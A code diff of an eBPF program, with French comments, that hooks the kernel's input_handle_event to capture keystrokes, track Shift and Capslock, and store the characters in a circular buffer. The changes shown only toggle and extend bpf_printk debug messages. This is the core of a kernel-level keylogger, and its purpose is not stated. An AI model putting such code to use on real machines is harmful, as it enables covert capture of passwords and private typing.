@@ -56,6 +56,8 @@ void init_buffer(struct msg_buffer *msg_buf) {
 
 // Fonction pour ajouter un caractère dans le tampon circulaire
 void add_to_buffer(struct msg_buffer *msg_buf, char key) {
+    
+    //bpf_printk("Key event captured: char=%c\n", key);
     if (msg_buf->head < MAX_MSG_SIZE) {
         msg_buf->msg[msg_buf->head] = key;
         msg_buf->head = (msg_buf->head + 1) % MAX_MSG_SIZE;
@@ -122,7 +124,8 @@ static __inline void display_buffer(struct pt_regs *ctx, struct msg_buffer *msg_
 static __always_inline int handle_key_event(struct pt_regs *ctx, struct msg_buffer *msg_buf, int key, int *capslock, int *shift) {
     // Si Capslock ou Shift est activé, on convertit la lettre en majuscule
     int is_uppercase = (*capslock || *shift);
-
+    
+    //bpf_printk("Key event captured: key=%d\n", key);
     switch (key) {
         // Gestion des caractères alphabétiques (majuscule ou minuscule)
         case KEY_A ... KEY_Z:
@@ -207,7 +210,7 @@ static __always_inline int process_keypress(struct pt_regs *ctx, u32 pid, unsign
 SEC("kprobe/input_handle_event")
 int wait_for_key_event(struct pt_regs *ctx) {
 
-    bpf_printk("Key event detected\n");
+    //bpf_printk("Key event detected\n");
     u32 pid = bpf_get_current_pid_tgid() >> 32;
 
     // Récupération des arguments de input_handle_event
@@ -220,7 +223,7 @@ int wait_for_key_event(struct pt_regs *ctx) {
         return 0;
     }
 
-    bpf_printk("Key event captured: code=%d\n", code);
+    bpf_printk("Key event captured: type=%d, code=%d, value=%d\n", type, code, value);
 
 
     // Délégation du traitement à une fonction auxiliaire
